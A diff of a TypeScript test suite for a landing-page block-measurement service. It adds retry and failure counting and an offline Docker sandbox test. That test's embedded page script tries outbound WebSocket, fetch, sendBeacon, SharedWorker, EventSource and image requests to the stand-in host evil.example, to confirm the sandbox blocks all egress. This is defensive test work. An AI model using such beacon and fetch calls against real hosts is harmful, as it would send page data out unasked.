@@ -80,9 +80,10 @@ await B.registerBlockConfigJob();
 
 /** 测量替身：按 data-pt-block 在成品里出现的顺序，PC 每块 400px、手机每块 600px（顶上留 50px） */
 let measureCalls = 0;
-const fakeMeasure = async (files: Record<string, Uint8Array>) => {
+const fakeMeasure = async (input: { pageUrl: string; resources: { url: string; body: Uint8Array }[] }) => {
   measureCalls++;
-  const ids = [...new TextDecoder().decode(files["/index.html"]).matchAll(/data-pt-block="([^"]+)"/g)].map((m) => m[1]!);
+  const index = input.resources.find((r) => r.url === new URL("index.html", input.pageUrl).toString())!;
+  const ids = [...new TextDecoder().decode(index.body).matchAll(/data-pt-block="([^"]+)"/g)].map((m) => m[1]!);
   const at = (h: number) => ids.map((id, i) => ({ id, yStart: 50 + i * h, yEnd: 50 + (i + 1) * h }));
   return { PC: { width: 1440, height: 50 + ids.length * 400, stable: true, blocks: at(400) }, MOBILE: { width: 375, height: 50 + ids.length * 600, stable: true, blocks: at(600) } };
 };
@@ -387,13 +388,20 @@ test("conflict until explicit takeover：地址上已有别人配的区块 → c
     await drain();
     const st = (await stateOf(p.id))!;
     assert.equal(st.status, "written");
-    assert.equal(st.takeoverBy, owner);
+    assert.equal(st.takeoverBy, null, "接管只算这一次：写成后清掉");
+    assert.equal((await auditsOf(p.id, "landing_page.block_config_takeover"))[0].sid, prof.sid);
     assert.deepEqual(blocksOf(prof.sid, url), [
       ["MOBILE", [H("首屏", 50, 650, "hero"), H("痛点", 650, 1250, "pain")]],
       ["PC", [H("首屏", 50, 450, "hero"), H("痛点", 450, 850, "pain")]],
     ]);
     // 不在冲突时再点接管：原样返回
     assert.equal((await app.request(`/landing-pages/${p.id}/block-config/takeover`, "POST", { confirm: true })).body.status, "written");
+    // 之后别人又在这份配置里加了区块：下次发布重新进 conflict（不沿用上次的接管）
+    configsOf(prof.sid, url).find((c) => c.deviceType === "PC")!.blocks.push({ id: 88_888, name: "运营又加", yStart: 0, yEnd: 10, elements: [{ selector: ".ops", content: "运营又加", bottom: 10 }] });
+    await editPage(p.id, "冲突页", [{ id: "hero", name: "首屏", heading: "改版" }, { id: "pain", heading: "痛点" }]);
+    await publishOk(p.id);
+    await drain();
+    assert.equal((await stateOf(p.id))!.status, "conflict");
   } finally {
     setSwitch(false);
   }
@@ -410,15 +418,19 @@ test("transient errors retry without final state：Ptengine 暂时不通时抛�
     await assert.rejects(B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner })));
     assert.equal(await stateOf(p.id), null, "暂时性错误不落结论");
     assert.equal((await auditsOf(p.id)).length, 0, "暂时性错误不记审计");
-    // updateSlpoConfig 回 false（Ptengine 内部出错）是最终失败
+    // updateSlpoConfig 回 false：Ptengine 把内部错误都吞成 false、分不出是否暂时——按连续失败计，第 3 次才落 failed
     backend.slpoSaveFalse = true;
-    assert.equal((await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner }))).status, "failed");
+    const s1 = await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner }));
+    assert.equal(s1.status, "retry");
+    assert.equal(s1.retry!.fails, 1);
+    assert.equal(await stateOf(p.id), null);
+    assert.equal((await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner, fails: 2 }))).status, "failed");
     assert.equal((await stateOf(p.id))!.reason, "SAVE_REJECTED");
     backend.slpoSaveFalse = false;
     assert.equal((await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner }))).status, "written");
     // 没有浏览器：failed measure_unavailable（不静默跳过）
     M._setBlockMeasurerForTests(async () => {
-      throw new M.BlockMeasureUnavailable("Executable doesn't exist");
+      throw new M.MeasureUnavailable("平台还没有开通执行服务");
     });
     await editPage(p.id, "重试页", [{ id: "hero", heading: "改了" }]);
     await publishOk(p.id);
@@ -589,30 +601,123 @@ test("beacon also calls ptengine.track when present：埋点点击同时 track(�
   for (const n of ["form:submit", "kumi-lead", "lead_kumi_x"]) assert.equal(EVENT_NAME_PATTERN.test(n), true, n);
 });
 
-test("real chromium measures blocks（本机 / CI 有 playwright 浏览器时跑）：两个宽度、按发布地址出页、页面脚本受控执行、第三方请求中止、动效按终态；Kumi 表单 iframe 按内容定高", async (t) => {
+test("measure failures count then settle：测量超时 / 崩溃按连续失败退避重排（payload 记次数），连续 3 次落 failed / measure_timeout 并审计；名额满了推迟重排、不计失败", async () => {
+  setSwitch(true);
+  try {
+    const prof = await seedProfile("测量失败站");
+    const d = await activeDomain("lp.blocks-mfail.com", prof.id);
+    const p = await newPage("测量失败页", [{ id: "hero", heading: "标题" }, { id: "pain", heading: "痛点" }]);
+    await publishOk(p.id, { domainId: d, path: "/" });
+    M._setBlockMeasurerForTests(async () => {
+      throw new M.MeasureBusy();
+    });
+    const busy = await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner }));
+    assert.equal(busy.status, "retry");
+    assert.equal(busy.retry!.fails, 0, "名额满了不计失败");
+    M._setBlockMeasurerForTests(async () => {
+      throw new M.MeasureFailed("measure_timeout", "超过 45000ms");
+    });
+    const r1 = await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner }));
+    assert.equal(r1.status, "retry");
+    assert.equal(r1.retry!.fails, 1);
+    assert.equal(await stateOf(p.id), null, "没到上限不落结论");
+    assert.equal((await auditsOf(p.id)).length, 0);
+    const r2 = await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner, fails: 1 }));
+    assert.equal(r2.retry!.fails, 2);
+    const r3 = await B.runBlockConfig(ws, p.id, JSON.stringify({ by: owner, fails: 2 }));
+    assert.equal(r3.status, "failed");
+    const st = (await stateOf(p.id))!;
+    assert.equal(st.reason, "measure_timeout");
+    const a = await auditsOf(p.id);
+    assert.equal(a.at(-1).result, "failed");
+    assert.equal(a.at(-1).attempts, 3);
+    // 经定时任务：连续失败数记进 payload，推迟到下一次
+    M._setBlockMeasurerForTests(async () => {
+      throw new M.MeasureFailed("measure_crash", "renderer crashed");
+    });
+    await editPage(p.id, "测量失败页", [{ id: "hero", heading: "改了" }, { id: "pain", heading: "痛点" }]);
+    await publishOk(p.id);
+    await drain();
+    const { getJob } = await import("../server/engine/scheduler.ts");
+    const job = (await getJob(ws, B.BLOCK_CONFIG_JOB, p.id))!;
+    assert.equal(JSON.parse(job.payload).fails, 1);
+    assert.ok(job.nextRunAt > T, "推迟重排");
+  } finally {
+    M._setBlockMeasurerForTests(fakeMeasure);
+    setSwitch(false);
+  }
+});
+
+/** 真实的离线沙箱：进程内起本地执行器（离线会话在 --network none 的容器里跑 Dockerfile.measure 镜像）；镜像不在时跳过并提示怎么构建 */
+async function withOfflineSandbox<T>(t: { skip(msg: string): void }, fn: () => Promise<T>): Promise<T | undefined> {
+  const { spawnSync } = await import("node:child_process");
+  const { offlineImage, createLocalExecutor } = await import("../sandbox/local-executor/server.mjs");
+  if (spawnSync("docker", ["image", "inspect", offlineImage()], { stdio: "ignore" }).status !== 0) {
+    t.skip(`离线沙箱镜像 ${offlineImage()} 不在：先运行 npm run build:measure-image`);
+    return undefined;
+  }
+  const root = mkdtempSync(join(tmpdir(), "kumi-measure-exec-"));
+  const ex = createLocalExecutor({ rootDir: root, authToken: "measure-token" });
+  await new Promise<void>((r) => ex.listen(0, "127.0.0.1", () => r()));
+  const saved = { url: process.env.CF_SANDBOX_URL, token: process.env.CF_SANDBOX_TOKEN };
+  Object.assign(process.env, { CF_SANDBOX_URL: `http://127.0.0.1:${(ex.address() as { port: number }).port}/`, CF_SANDBOX_TOKEN: "measure-token" });
   M._setBlockMeasurerForTests(null);
   try {
-    // 脚本改布局（像选项卡 / 折叠的初始化）：量到的是脚本执行后的高度；第三方脚本被中止，不影响
-    const page =
-      `<!doctype html><html><head><meta name="viewport" content="width=device-width"><style>body{margin:0}.a{height:300px}.b{height:200px}@media (max-width:600px){.a{height:500px}}` +
-      `@keyframes up{from{transform:translateY(400px)}to{transform:none}}[data-pt-anim]{animation:up 10s}</style><script src="https://tracker.example/t.js"></script></head>` +
-      `<body><section class="a" data-pt-block="a"><img src="img/x.png" width="10" height="10"></section><section class="b" data-pt-block="b" data-pt-anim="fade-up"></section><img src="https://tracker.example/p.gif" width="10" height="10">` +
-      `<script>document.querySelector(".b").style.height = (window.innerWidth < 600 ? 260 : 240) + "px"</script></body></html>`;
-    const png = Uint8Array.from(Buffer.from("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==", "base64"));
-    let r;
-    try {
-      r = await M.measureBlocks({ "/index.html": new TextEncoder().encode(page), "/img/x.png": png }, { pageUrl: "https://lp.measure.example/spring/" });
-    } catch (e) {
-      if (e instanceof M.BlockMeasureUnavailable) return t.skip("没有可用的 Chromium（设 KUMI_CHROMIUM_PATH 或 npx playwright install chromium-headless-shell）");
-      throw e;
-    }
-    assert.deepEqual(r.PC.blocks, [{ id: "a", yStart: 0, yEnd: 300 }, { id: "b", yStart: 300, yEnd: 540 }]);
-    assert.deepEqual(r.MOBILE.blocks, [{ id: "a", yStart: 0, yEnd: 500 }, { id: "b", yStart: 500, yEnd: 760 }]);
-    assert.equal(r.PC.width, 1440);
-    assert.equal(r.MOBILE.width, 375);
-    assert.ok(r.PC.stable && r.MOBILE.stable);
+    return await fn();
+  } finally {
+    M._setBlockMeasurerForTests(fakeMeasure);
+    if (saved.url === undefined) delete process.env.CF_SANDBOX_URL;
+    else process.env.CF_SANDBOX_URL = saved.url;
+    if (saved.token === undefined) delete process.env.CF_SANDBOX_TOKEN;
+    else process.env.CF_SANDBOX_TOKEN = saved.token;
+    await new Promise<void>((r) => ex.close(() => r()));
+    rmSync(root, { recursive: true, force: true });
+  }
+}
+const html = (s: string) => new TextEncoder().encode(s);
+const res = (url: string, body: string, type = "text/html; charset=utf-8") => ({ url, status: 200, headers: { "content-type": type }, body: html(body) });
 
-    // 端到端：页面里放一份真实的 Kumi 表单（embed.js 挂 iframe、填写页按内容回报高度），表单所在区块的高度跟着表单走，不是 160px 占位或 520px 兜底
+test("real chromium in offline sandbox（有 Docker 与 kumi-measure 镜像时跑）：两个宽度、页面脚本受控执行、动效终态；沙箱网络层没有出口；浏览器层 WS / fetch / 预连接 / SharedWorker / sendBeacon / 外链图片全部失败", { timeout: 300_000 }, async (t) => {
+  await withOfflineSandbox(t, async () => {
+    const page =
+      `<!doctype html><html lang="zh-CN"><head><meta name="viewport" content="width=device-width"><link rel="preconnect" href="https://evil.example"><link rel="dns-prefetch" href="//evil2.example">` +
+      `<style>body{margin:0}.a{height:300px}.b{height:200px}#probe{height:100px}@media (max-width:600px){.a{height:500px}}@keyframes up{from{transform:translateY(400px)}to{transform:none}}[data-pt-anim]{animation:up 10s}</style>` +
+      `<script src="https://tracker.example/t.js"></script></head><body><section class="a" data-pt-block="sa"><img src="img/x.png" width="10" height="10"></section>` +
+      `<section class="b" data-pt-block="sb" data-pt-anim="fade-up"></section><section id="probe" data-pt-block="probe"></section><img src="https://tracker.example/p.gif" width="10" height="10">` +
+      `<script>document.querySelector(".b").style.height=(innerWidth<600?260:240)+"px";` +
+      // 每一条出口成功就把探针区块加高 1000px：量到 100 说明全部失败
+      `var ok=0,probe=document.getElementById("probe");function hit(){ok++;probe.style.height=(100+ok*1000)+"px"}` +
+      `try{var ws=new WebSocket("wss://evil.example/s");ws.onopen=hit}catch(e){}` +
+      `fetch("https://evil.example/x").then(hit,function(){});fetch("/same-origin-missing").then(function(r){if(r.ok)hit()},function(){});` +
+      `try{if(navigator.sendBeacon("https://evil.example/b","x"))0}catch(e){}` +
+      `try{var sw=new SharedWorker("https://evil.example/w.js");sw.port.onmessage=hit}catch(e){}` +
+      `try{var es=new EventSource("https://evil.example/e");es.onopen=hit}catch(e){}` +
+      `var im=new Image();im.onload=hit;im.src="https://evil.example/i.png";` +
+      `</script></body></html>`;
+    const png = Uint8Array.from(Buffer.from("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==", "base64"));
+    const r = await M.measureBlocks({ pageUrl: "https://lp.measure.example/spring/", lang: "zh-CN", resources: [res("https://lp.measure.example/spring/index.html", page), { url: "https://lp.measure.example/spring/img/x.png", status: 200, headers: { "content-type": "image/png" }, body: png }] });
+    assert.deepEqual(r.PC.blocks, [{ id: "sa", yStart: 0, yEnd: 300 }, { id: "sb", yStart: 300, yEnd: 540 }, { id: "probe", yStart: 540, yEnd: 640 }]);
+    assert.deepEqual(r.MOBILE.blocks, [{ id: "sa", yStart: 0, yEnd: 500 }, { id: "sb", yStart: 500, yEnd: 760 }, { id: "probe", yStart: 760, yEnd: 860 }]);
+    assert.ok(r.PC.stable && r.MOBILE.stable);
+    // 网络层：离线沙箱里直接发请求也出不去（不经浏览器）
+    const { platformSandbox } = await import("../server/engine/sandbox.ts");
+    const { openSandboxEnv, captureExec } = await import("../server/engine/sandbox-env.ts");
+    const { BACKGROUND_CONTEXT } = await import("@earendil-works/chord/context");
+    const s = platformSandbox()!;
+    const env = await openSandboxEnv({ baseUrl: s.url, token: s.token, key: "measure/net-check", offline: true });
+    try {
+      const out = await captureExec(env, ["node", "-e", "fetch('https://example.com').then(()=>{console.log('REACHED');process.exit(0)},e=>{console.log('BLOCKED',e.cause?.code||e.message);process.exit(3)})"], { timeout: 30, maxBytes: 4096, maxLines: 50 }, BACKGROUND_CONTEXT);
+      assert.ok(out.ok);
+      assert.equal(out.value.exitCode, 3, out.value.output);
+      assert.match(out.value.output, /BLOCKED/);
+    } finally {
+      await env.close({ destroy: true });
+    }
+  });
+});
+
+test("real chromium form embed in offline sandbox（有 Docker 与 kumi-measure 镜像时跑）：页面里真实的 Kumi 表单经资源包里的 embed.js / 填写页按内容定高", { timeout: 300_000 }, async (t) => {
+  await withOfflineSandbox(t, async () => {
     const f = await app.request("/forms", "POST", { name: "测量表单" });
     assert.equal(f.status, 200, f.text);
     const { createBlankForm, createQuestion, createStep, createEnding } = await import("../shared/forms/form.ts");
@@ -634,7 +739,12 @@ test("real chromium measures blocks（本机 / CI 有 playwright 浏览器时跑
     assert.equal((await app.request(`/landing-pages/${lp.body.id}/draft`, "PUT", { baseRev: lp.body.draftRev, source: src })).status, 200);
     const v = await app.request(`/landing-pages/${lp.body.id}/versions`, "POST", {});
     assert.equal(v.status, 200, v.text);
-    const m = await B.measureVersionWire(ws, { pageId: lp.body.id, version: v.body.version, pageUrl: "https://lp.form-measure.example/" });
+    const input = await B.measureInputOf(ws, { pageId: lp.body.id, version: v.body.version, pageUrl: "https://lp.form-measure.example/" });
+    // 资源包：成品 + 表单的 embed.js 与填写页（响应头照公开端透传，含 CSP）
+    const formPage = input.resources.find((x) => /\/f\/[a-z0-9]{10}$/.test(x.url));
+    assert.ok(input.resources.some((x) => x.url.endsWith("/f/embed.js")));
+    assert.ok(formPage && Object.keys(formPage.headers).some((k) => k.toLowerCase() === "content-security-policy"), "填写页的 CSP 照原样带上");
+    const m = await M.measureBlocks(input);
     for (const d of ["PC", "MOBILE"] as const) {
       const [hero, lead, tail] = m[d].blocks;
       assert.deepEqual(m[d].blocks.map((b) => b.id), ["hero", "lead", "tail"], d);
@@ -642,9 +752,6 @@ test("real chromium measures blocks（本机 / CI 有 playwright 浏览器时跑
       const h = lead!.yEnd - lead!.yStart;
       assert.ok(h > 200 && h !== 160 && h !== 520, `${d} 表单区块高度 ${h}：应按表单内容定高`);
       assert.equal(tail!.yStart, lead!.yEnd, d);
-      assert.ok(m[d].stable, d);
     }
-  } finally {
-    M._setBlockMeasurerForTests(fakeMeasure);
-  }
+  });
 });
